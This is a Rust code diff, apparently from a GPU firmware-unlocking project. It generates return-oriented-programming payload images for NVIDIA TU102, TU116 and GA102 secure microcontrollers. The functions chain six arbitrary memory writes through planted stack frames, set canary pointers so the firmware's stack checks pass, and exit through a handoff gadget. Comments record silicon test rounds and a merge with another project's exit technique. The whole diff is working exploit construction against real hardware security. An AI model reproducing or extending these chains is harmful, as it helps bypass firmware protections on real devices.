@@ -532,7 +532,29 @@ pub fn six_pad(writes: &[(u32, u32)]) -> [(u32, u32); SIX_MAX_WRITES] {
 /// through 0x7EA4 (constructs the cleanup argument r10=3 internally);
 /// TU116's twin 0x7E9A takes it from the stack word [sp+8] instead
 /// (`exit_arg` plants it at payload 0xF9F8).
-fn synth_six_tu10x(writes: &[(u32, u32)], exit_pc: u32, exit_arg: Option<u32>) -> Vec<u8> {
+#[derive(Clone, Copy, PartialEq, Eq, Debug)]
+pub enum SixExit {
+    /// The stockflow-proven cascade: frame 6 carries r0 = 1 and routes
+    /// through the 0x1f89 shuffle into the $r2 pop at 0x1f96, whose frame
+    /// 7 supplies the exit pc (the exact pre-0x7ea4 register state the
+    /// stock golden constructs).
+    Cascade,
+    /// The gpu-unlock 3.0.0-beta merge: frame 6's pc is a PLAIN RET
+    /// (0x802F - verified `ret` in the pinned 610.43.03 TU102 build) and
+    /// the planted word at payload 0xF9E0 is the exit pc; the ret pops it
+    /// with sp landing 0xFFE4 (Zagitta's "sp=0xffe4"). Drops the 0x1f89
+    /// shuffle-cascade assumption entirely - one less gadget-contract
+    /// dependency, at the cost of trusting 0x7ea4's self-constructed
+    /// cleanup argument (r10 = 3 built internally on TU102).
+    PlainRetHop,
+}
+
+fn synth_six_tu10x(
+    writes: &[(u32, u32)],
+    exit_pc: u32,
+    exit_arg: Option<u32>,
+    exit: SixExit,
+) -> Vec<u8> {
     let writes = six_pad(writes);
     let mut p = vec![0u8; V67_SIZE];
     let fill = 0x4A7u32.to_le_bytes();
@@ -556,18 +578,29 @@ fn synth_six_tu10x(writes: &[(u32, u32)], exit_pc: u32, exit_arg: Option<u32>) -
         put(base, 0x6140); // frame k: r3 (the body's canary-check pointer)
         put(base + 0x14, 0x10B9); // frame k: ret -> write body
     }
-    // frame 6 @FFC8: r0 = 1, pc -> the 0x1f89 shuffle (r10<-r0) whose
-    // continuation pops frame 7 in the $r2 shape
-    put(0xF9C8, 0x6140); // frame 6: r3
-    put(0xF9D4, 1); // frame 6: r0 = 1 (the completion argument)
-    put(0xF9DC, 0x1F89); // frame 6: ret -> shuffle + $r2 pop
-    // frame 7 @FFE0 ($r2 shape: 3 regs popped, sp+=4, pc read at +0x10):
-    // pc -> the clean handoff exit
-    put(0xF9F0, exit_pc);
-    if let Some(v) = exit_arg {
-        // the TU116 exit tail (0x7eaa) reads its cleanup argument from
-        // [sp+8] = DMEM 0xFFF8 (TU102 constructs r10=3 internally)
-        put(0xF9F8, v);
+    put(0xF9C8, 0x6140); // frame 6: r3 (the body's canary-check pointer)
+    match exit {
+        SixExit::Cascade => {
+            // frame 6: r0 = 1, pc -> the 0x1f89 shuffle (r10<-r0) whose
+            // continuation pops frame 7 in the $r2 shape
+            put(0xF9D4, 1); // frame 6: r0 = 1 (the completion argument)
+            put(0xF9DC, 0x1F89); // frame 6: ret -> shuffle + $r2 pop
+            // frame 7 @FFE0 ($r2 shape: 3 regs popped, sp+=4, pc read at
+            // +0x10): pc -> the clean handoff exit
+            put(0xF9F0, exit_pc);
+            if let Some(v) = exit_arg {
+                // the TU116 exit tail (0x7eaa) reads its cleanup argument
+                // from [sp+8] = DMEM 0xFFF8 (TU102 constructs r10=3
+                // internally)
+                put(0xF9F8, v);
+            }
+        }
+        SixExit::PlainRetHop => {
+            // frame 6's r1/r0 slots stay fill (unused by the hop): pc ->
+            // plain ret, then the planted word @F9E0 is the exit pc
+            put(0xF9DC, 0x802F); // frame 6: ret -> plain ret
+            put(0xF9E0, exit_pc); // plain-ret pc source: the exit gadget
+        }
     }
     // slots: write-1 rides the entry pop (r1@FF44=V1, r0@FF48=A1), frames
     // 1..5 carry writes 2..6 in their popped r1/r0 slots (+8/+0xC)
@@ -596,7 +629,67 @@ fn synth_six_tu10x(writes: &[(u32, u32)], exit_pc: u32, exit_arg: Option<u32>) -
 /// check reads [r3=0x6140] = the fill and compares the saved r9, which
 /// mirrors the fill at dispatch).
 pub fn synth_six_tu102(writes: &[(u32, u32)]) -> Vec<u8> {
-    synth_six_tu10x(writes, 0x7EA4, None)
+    synth_six_tu102_r3(writes)
+}
+
+/// TU102 six-write chain, recipes.c FF38-$r3 dispatch contract (2026-12-02
+/// correction, supersedes the FF40-$r2 base): the silicon dispatch pop is
+/// the stock $r3-form at sp=0xFF38 — r3 @+0, r1/V @+8, r0/A @+C, pc @+0x14.
+/// Evidence: attempt12 (sixwrite) GREEN on the bench-day build and
+/// attempt14 (six-stockflow) GREEN with CANARY-PRE a=0xcbd walk evidence
+/// (the raw logs contradict the old "12-14 all failed" narrative); the
+/// 2026-12-01 FF40-$r2 planting was FALSIFIED (rounds #1/#2 zero-write +
+/// never-halt) and round #4's fixed sampler caught the death mechanism:
+/// mbox0=0x47 at sample 2 = the canary-fail spin (the __stack_chk_fail
+/// gadget writes 0x47 then self-loops — the FF40 entry leaves r3 = fill
+/// instead of 0x6140, so the first canary check fails and nothing halts).
+/// Ported verbatim from tests/recipes6_probe.rs synth_recipes_tu102
+/// (interp-green end to end). Write-1's A/V live IN the entry frame.
+pub fn synth_six_tu102_r3(writes: &[(u32, u32)]) -> Vec<u8> {
+    let writes = six_pad(writes);
+    let mut p = vec![0u8; V67_SIZE];
+    let fill = 0x4A7u32.to_le_bytes();
+    for w in p.chunks_exact_mut(4) {
+        w.copy_from_slice(&fill);
+    }
+    let mut put = |off: u32, v: u32| {
+        let o = off as usize;
+        assert!(o + 4 <= V67_SIZE, "six-r3 word {off:#x} outside the image");
+        p[o..o + 4].copy_from_slice(&v.to_le_bytes());
+    };
+    put(0x1100, 7);
+    put(0xF938, 0x6140); // entry r3 = canary pointer (the $r3 dispatch pop)
+    put(0xF940, writes[0].1); // entry r1 = V1
+    put(0xF944, writes[0].0); // entry r0 = A1
+    put(0xF94C, 0x10B9); // entry pc -> write body
+    for k in 0..5u32 {
+        let base = 0xF950 + 0x18 * k;
+        put(base, 0x6140); // frame k: r3
+        put(base + 0x14, 0x10B9); // frame k: pc -> write body
+    }
+    put(0xF9C8, 0x6140); // frame 6: r3
+    put(0xF9D4, 3); // frame 6: r0 = 3 (the 0xccb cleanup argument)
+    put(0xF9DC, 0x6521); // frame 6: ret -> SE/CSB handshake
+    put(0xF9E0, 0x7F27); // cleanup gadget
+    put(0xF9EC, 0x0CCB); // cleanup: final pass
+    put(0xF9F0, 0x7EA4); // HS clean handoff exit
+    for k in 1..6usize {
+        let base = 0xF950 + 0x18 * (k as u32 - 1);
+        put(base + 8, writes[k].1); // r1 = V_{k+1}
+        put(base + 0xC, writes[k].0); // r0 = A_{k+1}
+    }
+    p
+}
+
+/// TU102 six-write chain, MERGED exit (2026-12-01): the v3 $r2@FF40
+/// dispatch contract (silicon-anchored by the green stockflow 10w) with
+/// the gpu-unlock 3.0.0-beta plain-ret exit hop swapped in - the two
+/// public TU102 six-write derivations (ours FIELD-FAILED at the FF38
+/// dispatch, theirs unreleased-on-branch) contribute one half each.
+/// FIELD-UNPROVEN: interp-seeded walk only (tests/recipes6_probe.rs),
+/// bench pending.
+pub fn synth_six_tu102_direct(writes: &[(u32, u32)]) -> Vec<u8> {
+    synth_six_tu10x(writes, 0x7EA4, None, SixExit::PlainRetHop)
 }
 
 /// TU11x (TU116) six-write chain: the TU102 v3 dispatch contract with the
@@ -610,7 +703,7 @@ pub fn synth_six_tu102(writes: &[(u32, u32)]) -> Vec<u8> {
 /// Replay-pinned on TU116_image_dbg[..0x100]+sec_plain
 /// (tests/recipes6_probe.rs). FIELD-UNPROVEN: no TU11x silicon round yet.
 pub fn synth_six_tu11x(writes: &[(u32, u32)]) -> Vec<u8> {
-    synth_six_tu10x(writes, 0x7E9A, Some(3))
+    synth_six_tu10x(writes, 0x7E9A, Some(3), SixExit::Cascade)
 }
 
 /// GA102 six-write chain (fill 0x19c, entry = the $r3 epilogue 0x1156
